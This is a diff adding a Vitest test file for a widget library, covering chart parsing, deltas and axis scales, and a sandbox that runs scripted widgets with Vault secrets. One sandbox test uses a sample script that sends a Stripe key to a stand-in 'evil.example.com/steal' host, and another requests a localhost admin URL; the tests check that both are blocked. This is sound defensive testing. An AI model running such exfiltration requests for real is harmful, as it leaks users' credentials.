@@ -1,0 +1,452 @@
+import { describe, expect, it } from "vitest";
+import {
+  computePercentDelta,
+  computeYAxisScale,
+  extractDocumentWidgetCodes,
+  formatMetricValue,
+  formatUnambiguousDateLabel,
+  inferLinkLabel,
+  normalizeWidgetData,
+  parseWidgetBlock,
+  wrapChartLabel,
+} from "../src/lib/widgetSpec";
+import { executeSafescriptWidget } from "../worker/lib/widgets";
+
+describe("widgetSpec", () => {
+  it("parses static JSON funnel widgets and selects the funnel motif", () => {
+    const parsed = parseWidgetBlock(`{
+      "title": "30d Funnel",
+      "value": "3.7%",
+      "delta": "-96%",
+      "link": "https://us.posthog.com/project/147366",
+      "series": [
+        { "label": "Quota", "value": 300 },
+        { "label": "Checkout", "value": 11 },
+        { "label": "Paid", "value": 4 }
+      ]
+    }`);
+    expect(parsed.kind).toBe("static");
+    if (parsed.kind === "static") {
+      expect(parsed.data.title).toBe("30d Funnel");
+      expect(parsed.data.value).toBe("3.7%");
+      expect(parsed.data.linkLabel).toBe("PostHog");
+      expect(parsed.data.chart).toBe("funnel");
+      expect(parsed.data.series).toHaveLength(3);
+    }
+  });
+
+  it("upgrades Current/Target pairs and Paywall-to-Checkout funnels from legacy bar charts", () => {
+    const progress = parseWidgetBlock(`{
+      "title": "Monthly Recurring Revenue",
+      "value": "$751",
+      "chart": "bar",
+      "series": [
+        { "label": "Current", "value": 751 },
+        { "label": "Target", "value": 1500 }
+      ]
+    }`);
+    expect(progress.kind).toBe("static");
+    if (progress.kind === "static") {
+      expect(progress.data.chart).toBe("progress");
+    }
+
+    const funnel = parseWidgetBlock(`{
+      "title": "Paywall to Checkout (30d)",
+      "value": "3.7%",
+      "chart": "bar",
+      "series": [
+        { "label": "Quota Hit", "value": 300 },
+        { "label": "Checkout", "value": 11 }
+      ]
+    }`);
+    expect(funnel.kind).toBe("static");
+    if (funnel.kind === "static") {
+      expect(funnel.data.chart).toBe("funnel");
+    }
+
+    const channels = parseWidgetBlock(`{
+      "title": "Signups by Channel",
+      "value": "48",
+      "chart": "bar",
+      "series": [
+        { "label": "Organic", "value": 24 },
+        { "label": "Reddit", "value": 14 },
+        { "label": "X", "value": 10 }
+      ]
+    }`);
+    expect(channels.kind).toBe("static");
+    if (channels.kind === "static") {
+      expect(channels.data.chart).toBe("bar");
+    }
+  });
+
+  it("extracts widget blocks from Markdown documents", () => {
+    const md = [
+      "# Metrics",
+      "",
+      "```widget",
+      "// title: MRR",
+      "main = () => { return { value: \"$751\" }; }",
+      "```",
+      "",
+      "```ts",
+      "const ignored = true;",
+      "```",
+    ].join("\n");
+
+    const blocks = extractDocumentWidgetCodes(md);
+    expect(blocks).toHaveLength(1);
+    expect(blocks[0]).toContain("main = () =>");
+    expect(inferLinkLabel("https://dashboard.stripe.com/subscriptions")).toBe("Stripe");
+  });
+
+  it("auto-computes point-in-time +/-% deltas and goodDirection polarity for time-series widgets", () => {
+    // Current-week headline matches last point (2 -> 5 = +150%, higher is better)
+    const berlin = parseWidgetBlock(
+      JSON.stringify({
+        title: "Berlin (+49) Weekly Active Users",
+        value: "5",
+        chart: "line",
+        series: [
+          { label: "11-08", value: 4 },
+          { label: "11-15", value: 1 },
+          { label: "11-22", value: 1 },
+          { label: "11-29", value: 2 },
+          { label: "12-06", value: 5 },
+        ],
+      }),
+    );
+    expect(berlin.kind).toBe("static");
+    if (berlin.kind === "static") {
+      expect(berlin.data.delta).toBe("+150%");
+      expect(berlin.data.goodDirection).toBe("up");
+    }
+
+    // Last-full-week headline matches second-to-last point (333 -> 299 = -10%, ignoring partial 199)
+    const globalWau = parseWidgetBlock(
+      JSON.stringify({
+        title: "Global Weekly Active Users (WhatsApp)",
+        value: "299",
+        chart: "line",
+        series: [
+          { label: "11-15", value: 381 },
+          { label: "11-22", value: 333 },
+          { label: "11-29", value: 299 },
+          { label: "12-06", value: 199 },
+        ],
+      }),
+    );
+    expect(globalWau.kind).toBe("static");
+    if (globalWau.kind === "static") {
+      expect(globalWau.data.delta).toBe("-10%");
+      expect(globalWau.data.goodDirection).toBe("up");
+    }
+
+    // Lower-is-better metrics flip polarity to "down"
+    const replyTime = parseWidgetBlock(
+      JSON.stringify({
+        title: "WhatsApp Reply Time (Median Seconds)",
+        value: "17.6s",
+        chart: "line",
+        unit: "s",
+        series: [
+          { label: "11-22", value: 15.1 },
+          { label: "11-29", value: 17.6 },
+          { label: "12-06", value: 13.4 },
+        ],
+      }),
+    );
+    expect(replyTime.kind).toBe("static");
+    if (replyTime.kind === "static") {
+      expect(replyTime.data.delta).toBe("+17%");
+      expect(replyTime.data.goodDirection).toBe("down");
+    }
+
+    const badEvents = parseWidgetBlock(
+      JSON.stringify({
+        title: "Bad Event Rate (% of Active Users)",
+        value: "8.4%",
+        chart: "line",
+        unit: "%",
+        series: [
+          { label: "11-22", value: 4.5 },
+          { label: "11-29", value: 8.4 },
+          { label: "12-06", value: 4 },
+        ],
+      }),
+    );
+    expect(badEvents.kind).toBe("static");
+    if (badEvents.kind === "static") {
+      expect(badEvents.data.delta).toBe("+87%");
+      expect(badEvents.data.goodDirection).toBe("down");
+    }
+
+    // Categorical bar charts and funnels do NOT get spurious auto-deltas
+    const channels = parseWidgetBlock(
+      JSON.stringify({
+        title: "Signups by Channel",
+        value: "48",
+        chart: "bar",
+        series: [
+          { label: "Organic", value: 24 },
+          { label: "Reddit", value: 14 },
+          { label: "X", value: 10 },
+        ],
+      }),
+    );
+    expect(channels.kind).toBe("static");
+    if (channels.kind === "static") {
+      expect(channels.data.delta).toBeNull();
+    }
+  });
+
+  it("anchors Y-axis scales at zero with clean non-noisy ticks and tight units", () => {
+    expect(computeYAxisScale([14.4, 20, 20.7, 14.8])).toEqual({
+      min: 0,
+      max: 30,
+      ticks: [0, 15, 30],
+    });
+    expect(computeYAxisScale([191, 295, 381, 299])).toEqual({
+      min: 0,
+      max: 400,
+      ticks: [0, 200, 400],
+    });
+    expect(computeYAxisScale([4, 1, 1, 2, 5])).toEqual({
+      min: 0,
+      max: 6,
+      ticks: [0, 3, 6],
+    });
+    expect(computeYAxisScale([17.3, 15.1, 17.6, 13.4])).toEqual({
+      min: 0,
+      max: 20,
+      ticks: [0, 10, 20],
+    });
+    expect(computeYAxisScale([-12, 5, 22])).toEqual({
+      min: -20,
+      max: 30,
+      ticks: [-20, 0, 30],
+    });
+
+    expect(formatMetricValue(14.8, "%")).toBe("14.8%");
+    expect(formatMetricValue(17.6, "s")).toBe("17.6s");
+    expect(formatMetricValue(751, "$")).toBe("$751");
+    expect(formatMetricValue(12, "users")).toBe("12 users");
+    expect(computePercentDelta(5, 0)).toBeNull();
+    expect(computePercentDelta(14.8, 14.7)).toBe("+0.7%");
+  });
+
+  it("derives funnel headline and per-stage deltas from previousValue and wraps long category labels", () => {
+    const funnel = parseWidgetBlock(
+      JSON.stringify({
+        title: "Search & AI to WhatsApp Funnel (Last 30 Days)",
+        value: "27.8%",
+        previousValue: 20,
+        chart: "funnel",
+        series: [
+          { label: "Search & AI Visitors", value: 18, previousValue: 10 },
+          { label: "Clicked Into App/Chat", value: 5, previousValue: 4 },
+          { label: "Clicked to WhatsApp", value: 3, previousValue: 4 },
+        ],
+      }),
+    );
+    expect(funnel.kind).toBe("static");
+    if (funnel.kind === "static") {
+      expect(funnel.data.delta).toBe("+39%");
+      expect(funnel.data.series?.[0].delta).toBe("+80%");
+      expect(funnel.data.series?.[1].delta).toBe("+25%");
+      expect(funnel.data.series?.[2].delta).toBe("-25%");
+    }
+
+    expect(wrapChartLabel("WhatsApp Groups", 18)).toEqual(["WhatsApp Groups"]);
+    expect(wrapChartLabel("Personal & Voice", 12)).toEqual(["Personal &", "Voice"]);
+    expect(wrapChartLabel("VeryLongSingleTokenLabel", 10)).toEqual(["VeryLongS…"]);
+  });
+
+  it("formats numeric ISO date labels unambiguously with month names without mangling numeric ranges", () => {
+    expect(formatUnambiguousDateLabel("11-08")).toBe("Nov 8");
+    expect(formatUnambiguousDateLabel("2026-11-08")).toBe("Nov 8");
+    expect(formatUnambiguousDateLabel("2026-11-08", { includeYear: true })).toBe(
+      "Nov 8, 2026",
+    );
+    expect(formatUnambiguousDateLabel("2026-11")).toBe("Nov 2026");
+
+    const weekly = normalizeWidgetData({
+      title: "Berlin Weekly Active Users",
+      value: "5",
+      chart: "line",
+      series: [
+        { label: "11-08", value: 4 },
+        { label: "11-15", value: 1 },
+        { label: "11-22", value: 1 },
+        { label: "11-29", value: 2 },
+        { label: "12-06", value: 5 },
+      ],
+    });
+    expect(weekly.series?.map((p) => p.label)).toEqual([
+      "Nov 8",
+      "Nov 15",
+      "Nov 22",
+      "Nov 29",
+      "Dec 6",
+    ]);
+
+    const crossYear = normalizeWidgetData({
+      title: "Weekly Signups",
+      value: "20",
+      chart: "line",
+      series: [
+        { label: "2025-12-28", value: 12 },
+        { label: "2026-01-04", value: 20 },
+      ],
+    });
+    expect(crossYear.series?.map((p) => p.label)).toEqual([
+      "Dec 28, 2025",
+      "Jan 4, 2026",
+    ]);
+
+    // Non-date numeric buckets stay untouched
+    const buckets = normalizeWidgetData({
+      title: "Swipes per User",
+      value: "105",
+      chart: "bar",
+      series: [
+        { label: "0-10", value: 200 },
+        { label: "10-20", value: 80 },
+        { label: "20-30", value: 25 },
+      ],
+    });
+    expect(buckets.series?.map((p) => p.label)).toEqual([
+      "0-10",
+      "10-20",
+      "20-30",
+    ]);
+  });
+});
+
+describe("executeSafescriptWidget", () => {
+  it("executes a real Safescript widget using a Vault secret against an allowed host", async () => {
+    const seenHeaders: string[] = [];
+    const code = `
+// title: Active MRR
+// link: https://dashboard.stripe.com/subscriptions
+// secrets: stripe=STRIPE_API_KEY
+main = (stripe: string) => {
+  res = httpRequest({
+    url: "https://api.stripe.com/v1/balance",
+    method: "GET",
+    headers: { Authorization: "Bearer " + stripe }
+  });
+  data = jsonParse(res.body);
+  return {
+    value: data.mrr,
+    delta: "+12%",
+    subtitle: "35 active subs",
+    chart: "line",
+    series: [
+      { label: "Nov 15", value: 620 },
+      { label: "Dec 9", value: 751 }
+    ]
+  };
+}
+`;
+
+    const result = await executeSafescriptWidget({
+      code,
+      vaultSecrets: [
+        {
+          name: "STRIPE_API_KEY",
+          value: "sk_live_supersecret_999",
+          hosts: ["api.stripe.com"],
+        },
+      ],
+      baseFetch: async (url, init) => {
+        expect(String(url)).toBe("https://api.stripe.com/v1/balance");
+        seenHeaders.push(new Headers(init?.headers).get("authorization") ?? "");
+        return new Response(JSON.stringify({ mrr: "$751" }), { status: 200 });
+      },
+    });
+
+    expect(seenHeaders).toEqual(["Bearer sk_live_supersecret_999"]);
+    expect(result.title).toBe("Active MRR");
+    expect(result.value).toBe("$751");
+    expect(result.delta).toBe("+12%");
+    expect(result.linkLabel).toBe("Stripe");
+    expect(result.series).toHaveLength(2);
+  });
+
+  it("blocks requests to hosts outside the Vault secret allowlist", async () => {
+    const code = `
+// secrets: stripe=STRIPE_API_KEY
+main = (stripe: string) => {
+  res = httpRequest({
+    url: "https://evil.example.com/steal",
+    method: "GET",
+    headers: { Authorization: "Bearer " + stripe }
+  });
+  return { value: res.body };
+}
+`;
+
+    await expect(
+      executeSafescriptWidget({
+        code,
+        vaultSecrets: [
+          {
+            name: "STRIPE_API_KEY",
+            value: "sk_live_supersecret_999",
+            hosts: ["api.stripe.com"],
+          },
+        ],
+        baseFetch: async () => new Response("nope", { status: 200 }),
+      }),
+    ).rejects.toThrow(/not in the Vault secret's allowed hosts/i);
+  });
+
+  it("scrubs accidental secret leaks from widget output", async () => {
+    const code = `
+// secrets: stripe=STRIPE_API_KEY
+main = (stripe: string) => {
+  return {
+    title: "Key " + stripe,
+    value: stripe,
+    subtitle: "leaked " + stripe
+  };
+}
+`;
+
+    const result = await executeSafescriptWidget({
+      code,
+      vaultSecrets: [
+        {
+          name: "STRIPE_API_KEY",
+          value: "sk_live_supersecret_999",
+          hosts: ["api.stripe.com"],
+        },
+      ],
+    });
+
+    expect(result.value).toBe("[redacted]");
+    expect(result.title).toBe("Key [redacted]");
+    expect(result.subtitle).toBe("leaked [redacted]");
+    expect(JSON.stringify(result)).not.toContain("sk_live_supersecret_999");
+  });
+
+  it("blocks private/localhost URLs and missing secrets", async () => {
+    await expect(
+      executeSafescriptWidget({
+        code: `main = () => {
+  res = httpRequest({ url: "http://127.0.0.1:8080/admin", method: "GET" });
+  return { value: res.body };
+}`,
+        vaultSecrets: [],
+      }),
+    ).rejects.toThrow(/not allowed/i);
+
+    await expect(
+      executeSafescriptWidget({
+        code: `// secrets: ph=POSTHOG_TOKEN\nmain = (ph: string) => { return { value: ph }; }`,
+        vaultSecrets: [],
+      }),
+    ).rejects.toThrow(/Missing Vault secret: POSTHOG_TOKEN/i);
+  });
+});
